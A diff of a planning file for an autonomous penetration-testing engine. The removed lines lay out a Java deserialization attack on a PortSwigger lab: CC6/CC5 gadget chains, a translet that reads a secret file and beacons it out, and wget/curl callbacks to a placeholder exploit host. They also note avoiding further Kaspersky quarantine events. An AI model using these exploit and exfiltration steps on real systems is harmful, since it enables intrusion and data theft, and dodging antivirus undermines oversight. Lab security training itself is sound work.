@@ -1,40 +1,34 @@
-# PLAN(已冻结 AUTO_FROZEN) — Stage 3 攻坚第 12 窗口
+# PLAN（AUTO_FROZEN）— Camty 引擎自主作战能力修复
 
-验收标准(可测):
-- [ ] A1: exploit server access log 出现非浏览器来源的 /x/* 请求(服务端代码执行证据)
-- [ ] A2: 拿到 /home/carlos/secret 内容并 POST /submitSolution answer=<内容> → {"correct":true}
-- A1 是 A2 的前置;两者都有日志/响应为证。
+## 目标
 
-## 冻结计划
+把 2026-12-21 代码审计中「拖垮自主作战」的 P0/P1 项落地为可测修复。
 
-### P0 本地构建与验证(不烧窗口)
-1. 写 Java 驱动(经 javassist,复用 utils-bundle.jar 内部库):
-   - javassist 动态生成 AbstractTranslet 子类,static block 内:
-     a. 先发纯 JDK HttpURLConnection 信标(URL /x/alive?g=<gadget名>)
-     b. 读 /home/carlos/secret(容错,失败发 /x/err?e=异常摘要)
-     c. 内容 URL 编码后 GET /x/s?d=<内容>
-   - 反射组装 TemplatesImpl(_bytecodes/_name/_tfactory)
-   - 以 CC6 结构封包(HashSet→TiedMapEntry→LazyMap→ChainedTransformer→InvokerTransformer("newTransformer"));CC5 结构备用
-   - 序列化 → gzip → base64 → URL 编码 → cookie 值
-2. 本地 E2E 验证: python http.server 127.0.0.1:PORT 作信标靶;`java -cp utils-bundle.jar Driver` 反序列化载荷 → 本地 access log 必须出现三连信标。测试文件用本地造的占位 secret 文件。
-3. 同场生成: CC5 'wget http://<EXP>/x/w5'、CC6 'wget ...x/w6'、CC6 'curl ...x/c6'、CBU1 translet 版、Jdk7u21 translet 版(载具矩阵,一次备齐)。
+## 非目标
 
-### P1 开窗口
-浏览器 automation: portswigger.net examapps → Start again → START → 新实例 + exploit server 地址;更新 engagement YAML。
+- 不做完整事件驱动引擎重写（ARTEX debounce 事件循环）——高风险架构改动，另轮评估。
+- 不做完整 LLM compaction——先保留 transcript 截断，待 planner 可见性修复后评估。
+- 不做外部发布/提交/推送。
 
-### P2 打靶(矩阵,逐个触发,间隔 0.3s)
-- 顺序: CC6-translet → CC5-translet → CC6 wget → CC5 wget → CC6 curl → CBU1 → Jdk7u21 → 其余 22 gadget wget(复测)
-- 每发后查 exploit access log;任何 /x/* 命中 → 停止矩阵。
+## 任务拆分（文件不重叠）
 
-### P3 收获与提交
-- access log 出现 /x/s?d=<内容> → URL 解码 → POST /submitSolution answer=<内容>(csrf 从页面取)→ {"correct":true} 即 A2 达成。
-- 若只有 alive/err 信标: 换 /x/err 摘要调试迭代(在窗口内迭代修复字节码)。
+### A. LLM 路由加固 — `camty/llm/router.py`, `tests/test_platform.py`
+- A1 `_chat_openai` / `_parse_responses_output` 的工具参数 JSON 安全解析（畸形/截断不抛异常）。
+- A2 `_post_stream` 完整性校验：流结束必须见到 `[DONE]` 或 `finish_reason`，否则 `LLMError`（防半截输出当完整响应）。
+- A3 anthropic / responses 协议的流式路径覆盖（`LLM_STREAM` 开时生效，含单元测试）。
 
-### 回退线(矩阵全灭时)
-- R1: 旧版 ysoserial(d367e379d9)重打包下载,复测 CC5/CC6。
-- R2: 编码变体重测(ps_deser_v2.py 的 A-E 变体 + 双重编码)。
-- R3: AdminPrefs 字段值 sink 深挖(theme/quote 路径化);posts 7 列补倾。
-- R4: 高延迟差异(信标阻塞时间差)侧信道。
+### B. 通用工具面 — 新增 `camty/adapters/http_request.py`, `camty/adapters/evidence_read.py`; `camty/adapters/registry.py`; `tests/test_upgrades.py`
+- B1 `http-request`：任意 method/url/headers/body/timeout，scope 校验 + 审计 + 证据落盘，Chrome 指纹优先回退 urllib。
+- B2 `evidence-read`：按路径/偏移读证据全文，限制在 evidence_dir 内（防穿越）。
+- B3 注册进 REGISTRY；遵守适配器完整性测试（name/description/schema）。
 
-## 纪律
-- 只打 scope 内域名;不碰 _lab/_lab_analytics;不删账号;停于 2h 窗口;Kaspersky 只用已验证存活路径,不再触发新的隔离事件。
+### C. 引擎状态机与结果截断 — `camty/agent/engine.py`, `camty/agent/runner.py`, `camty/agent/explore.py`, `tests/test_engine_fixes.py`
+- C1 `TOOL_RESULT_LIMIT` 可配置（`CAMTY_TOOL_RESULT_LIMIT`，默认提高）并改为结构合法截断（共享 helper，不再切 JSON 中间）。
+- C2 启动时回收 stale `running` 意图（重新入队 pending），防僵尸卡死。
+- C3 `PER_INTENT_STEPS` / `MAX_RESPAWN` 支持环境变量配置；`_steps` 与 `_model_error_retries` 等并发访问加锁。
+
+## 验收标准
+
+- 各模块新增测试覆盖上述行为并全绿；全量回归通过。
+- 独立评审（fresh reviewer）无 Critical/High。
+- 不引入敏感文件、不改变既有适配器/引擎的默认语义（除明确修复项）。
